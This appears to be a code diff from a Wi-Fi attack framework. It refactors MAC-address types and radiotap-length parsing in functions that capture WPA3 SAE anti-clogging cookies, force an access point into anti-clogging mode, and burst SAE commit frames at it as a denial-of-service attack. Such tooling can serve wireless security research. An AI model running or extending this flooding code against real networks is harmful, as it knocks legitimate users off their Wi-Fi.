@@ -8,6 +8,8 @@
 
 #include "attacks/DoS_hard/cookie_guzzler/capture_commit_values.h"
 #include "attacks/DoS_soft/bl0ck/bl0ck.h"
+#include "attacks/mc_mitm/wifi_util.h"
+#include "net_parser/radiotap_defs.h"
 #include "attacks/components/sniffer_helper.h"
 #include "ex_program/external_actors/ExternalConn.h"
 #include "interrupt.h"
@@ -26,13 +28,13 @@ optional<ACMCookie> parse_acm_response(const frame_raw_t &frame) {
 	const auto sae = sae_helper::parse_sae_commit(frame);
 	if(!sae || sae->token.empty()) return nullopt;
 
-	const uint16_t radiotap_len = *reinterpret_cast<const uint16_t *>(frame.data() + 2);
-	if(frame.size() < static_cast<size_t>(radiotap_len + 10)) return nullopt;
+	const uint16_t radiotap_len = radiotap::get_rt_len(frame);
+	if(!radiotap_len || frame.size() < radiotap_len + offsetof(dot11::MgmtHdr, addr2)) return nullopt;
 
-	return ACMCookie{ .sta_mac = HWAddress<6>(frame.data() + radiotap_len + 4), .token = sae->token };
+	return ACMCookie{ .sta_mac = MacAddr(frame.data() + radiotap_len + offsetof(dot11::MgmtHdr, addr1)), .token = sae->token };
 }
 
-void capture_cookies(const string &sniff_iface, const HWAddress<6> &ap_mac, CookieStore &store) {
+void capture_cookies(const string &sniff_iface, const MacAddr &ap_mac, CookieStore &store) {
 	SnifferConfiguration cfg;
 	cfg.set_immediate_mode(true);
 	cfg.set_timeout(100); //TODO hardcoded
@@ -58,7 +60,7 @@ void capture_cookies(const string &sniff_iface, const HWAddress<6> &ap_mac, Cook
 }
 
 pair<ACMCookie, int> trigger_acm(const string &iface, const string &sniff_iface, const string &att_mac,
-	const HWAddress<6> &ap_mac, const int acm_pause_millisec, const int trigger_count,
+	const MacAddr &ap_mac, const int acm_pause_millisec, const int trigger_count,
 	const sae_helper::SAEPair &sae_params, const int burst_size) {
 	auto [fd, addr] = bl0ck_attack::get_unblocking_socket(iface);
 
@@ -84,10 +86,9 @@ pair<ACMCookie, int> trigger_acm(const string &iface, const string &sniff_iface,
 			milliseconds(acm_pause_millisec),
 			[&](const frame_raw_t &res_frame) -> optional<ACMCookie> {
 				if(const auto sae = sae_helper::parse_sae_commit(res_frame)) {
-					const uint16_t rt_len =
-						res_frame.size() >= 4u ? static_cast<uint16_t>(res_frame[2] | (res_frame[3] << 8)) : 0;
-					if(res_frame.size() >= static_cast<size_t>(rt_len) + 16u) {
-						const HWAddress<6> from(res_frame.data() + rt_len + 10);
+					const uint16_t rt_len = radiotap::get_rt_len(res_frame);
+					if(rt_len && res_frame.size() >= rt_len + offsetof(dot11::MgmtHdr, addr2) + MacAddr::len) {
+						const MacAddr from(res_frame.data() + rt_len + offsetof(dot11::MgmtHdr, addr2));
 						if(++any_frames <= 3)
 							log(LogLevel::DEBUG, "trigger_acm: frame from={} status={} scalar={}",
 								from, sae->status, sae->scalar.size());
@@ -112,7 +113,7 @@ pair<ACMCookie, int> trigger_acm(const string &iface, const string &sniff_iface,
 	throw run_err("ACM not activated after {} frames", trigger_count);
 }
 
-void burst_with_cookies(const string &iface, const string &sta_mac, const HWAddress<6> &ap_mac, CookieStore &store,
+void burst_with_cookies(const string &iface, const string &sta_mac, const MacAddr &ap_mac, CookieStore &store,
 	const int attack_time_sec, const sae_helper::SAEPair &sae_params, const size_t burst_size,
 	const size_t frames_per_second_limit, const int /*cookie_wait_ms*/) {
 	auto [fd, addr] = bl0ck_attack::get_unblocking_socket(iface);
